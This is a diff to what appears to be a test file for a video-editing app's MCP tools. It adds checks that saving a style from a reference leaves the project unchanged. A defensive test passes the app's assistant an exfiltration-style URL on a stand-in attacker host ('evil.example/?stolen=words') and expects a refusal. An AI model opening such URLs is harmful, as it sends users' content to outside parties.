@@ -13,6 +13,7 @@ import { StdioClientTransport } from '@modelcontextprotocol/sdk/client/stdio.js'
 import { run } from '../server/ffmpeg.ts'
 import { ROOT } from '../server/paths.ts'
 import { isPrivate, publicLink } from '../server/reference.ts'
+import { PARTS } from '../shared/recipe.ts'
 import { moments, pacing, site, sitesIn } from '../shared/reference.ts'
 
 const PORT = 5600 + Math.floor(Math.random() * 90), BASE = `http://127.0.0.1:${PORT}`, WIN = process.platform === 'win32'
@@ -73,7 +74,10 @@ test('a reference is studied, kept, and never put in the project', { skip: WIN }
   const n = (await calls()).length; await use(other, 'watch_reference', { url }); assert.equal((await calls()).length, n, 'fetched once')
   const near = await use(other, 'look_at_reference', { reference: a.reference, from: 1.5, to: 2.5 }); assert.deepEqual(JSON.parse(near.text).cutsAt, [2]); assert.ok(near.picture)
   assert.ok((await use(other, 'look_at_reference', { reference: a.reference, times: [0, 99] })).picture); assert.ok((await use(other, 'look_at_reference', { reference: '../../p' })).error)
-  assert.equal((await (await fetch(`${BASE}/api/state`)).json()).project.assets.length, 0)
+  // A style can be learned from it, and the project stays as it was.
+  const book = PARTS.map(p => `## ${p}\n- Three flat colors, with cuts at 2 and 3 seconds and nothing else moving at all.`).join('\n'), kept = await use(other, 'save_style_from_project', { name: 'Flat', playbook: book, reference: a.reference, colors: { primary: '#ff0000' }, heading_font: 'poster' }); assert.ok(!kept.error, kept.text)
+  const rules = JSON.parse((await use(other, 'get_style_playbook', { style_id: 'Flat' })).text); assert.match(rules.howItWasMade, /Shot by shot[^]*2s to 3s \(1 s\)/); assert.equal(rules.tokens.colors.primary, '#ff0000'); assert.equal(rules.tokens.headingFont, 'poster')
+  const now = (await (await fetch(`${BASE}/api/state`)).json()).project; assert.equal(now.assets.length, 0); assert.equal(now.settings.style, null)
 })
 test('the app\'s own assistant only opens sites the user named', { skip: WIN }, async () => {
   const no = await use(own, 'watch_reference', { url: 'https://evil.example/?stolen=words' }); assert.ok(no.error); assert.match(no.text, /has not given a link/)
